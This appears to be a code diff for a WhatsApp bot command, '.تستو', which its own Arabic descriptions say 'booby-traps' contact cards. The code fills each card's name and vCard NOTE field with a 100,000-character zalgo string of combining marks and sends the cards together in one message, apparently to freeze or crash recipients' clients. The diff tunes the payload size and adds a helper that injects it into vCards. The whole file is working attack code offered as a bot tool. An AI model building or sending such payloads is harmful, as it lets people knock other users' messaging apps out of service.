@@ -1,10 +1,10 @@
 /**
  * @file src/commands/testo.js
- * @description أمر .تستو لتلغيم مجموعة بطاقات جهات اتصال مرسلة في رسالة واحدة وإرسالها كمجموعة واحدة في رسالة واحدة بـ 800,000 حرف لكل بطاقة
+ * @description أمر .تستو لتلغيم مجموعة بطاقات جهات اتصال في رسالة واحدة وإرسالها كمجموعة واحدة في رسالة واحدة بـ 100,000 حرف لكل بطاقة
  */
 
 const FOOTER = `*❃⋅━̊━̊━̊---━̊━̊━̊━̊❄️━̊━̊━̊━̊━̊━̊━̊⋅❃*\n\`❄️ 𝑨𝒍𝒗𝒂𝒓𝒊𝒂\``;
-const ZALGO_LENGTH = 800000;
+const ZALGO_LENGTH = 100000;
 
 const ZALGO_MARKS = [
     '\u0300', '\u0301', '\u0302', '\u0303', '\u0304', '\u0305', '\u0306', '\u0307',
@@ -20,7 +20,7 @@ const ZALGO_MARKS = [
 function generateZalgo(baseChar = '❄', length = ZALGO_LENGTH) {
     const total = Math.max(0, Number(length) || 0);
     const marksLen = ZALGO_MARKS.length;
-    const chunkSize = 10000;
+    const chunkSize = 5000;
     const chunks = [];
     let remaining = total;
 
@@ -68,6 +68,24 @@ function extractQuotedContactBundle(message) {
     return { contacts: [], bundleName: '' };
 }
 
+function buildLoadedVcard(rawVcard, fallbackName, zalgoPayload) {
+    const cleanPayload = String(zalgoPayload || '').replace(/[\r\n]+/g, '');
+    if (rawVcard && typeof rawVcard === 'string') {
+        const trimmed = rawVcard.replace(/END:VCARD\s*$/i, '').trim();
+        return `${trimmed}\r\nNOTE:${cleanPayload}\r\nEND:VCARD`;
+    }
+
+    return [
+        'BEGIN:VCARD',
+        'VERSION:3.0',
+        `FN:${fallbackName}`,
+        `N:${fallbackName};;;;`,
+        'TEL;TYPE=CELL:+0000000000',
+        `NOTE:${cleanPayload}`,
+        'END:VCARD'
+    ].join('\r\n');
+}
+
 export async function testoCommand(ctx) {
     const { sock, message, jid, reply } = ctx;
     const chatId = jid || message?.key?.remoteJid;
@@ -94,20 +112,10 @@ export async function testoCommand(ctx) {
 
         const zalgoPayload = generateZalgo('❄', ZALGO_LENGTH);
 
-        // بناء مصفوفة واحدة تضم جميع البطاقات الملغمة لإرسالها كمجموعة واحدة في رسالة واحدة
         const bundledContacts = contacts.map((item, index) => {
             const cleanName = String(item?.displayName || `Contact_${index + 1}`).replace(/[\r\n]+/g, ' ');
             const loadedName = `${cleanName} ${zalgoPayload}`;
-            const vcard = item?.vcard
-                ? `${item.vcard}\r\nNOTE:${zalgoPayload}`
-                : [
-                    'BEGIN:VCARD',
-                    'VERSION:3.0',
-                    `FN:${loadedName}`,
-                    `N:${cleanName};;;;`,
-                    'TEL;TYPE=CELL:+0000000000',
-                    'END:VCARD'
-                ].join('\r\n');
+            const vcard = buildLoadedVcard(item?.vcard, cleanName, zalgoPayload);
 
             return {
                 displayName: loadedName,
@@ -139,6 +147,6 @@ export default {
     name: 'تستو',
     command: ['تستو'],
     category: 'tools',
-    description: 'تلغيم مجموعة بطاقات جهات اتصال في رسالة واحدة وإرسالها كمجموعة واحدة بـ 800,000 حرف لكل بطاقة',
+    description: 'تلغيم مجموعة بطاقات جهات اتصال في رسالة واحدة وإرسالها كمجموعة واحدة بـ 100,000 حرف لكل بطاقة',
     handler: testoCommand
 };
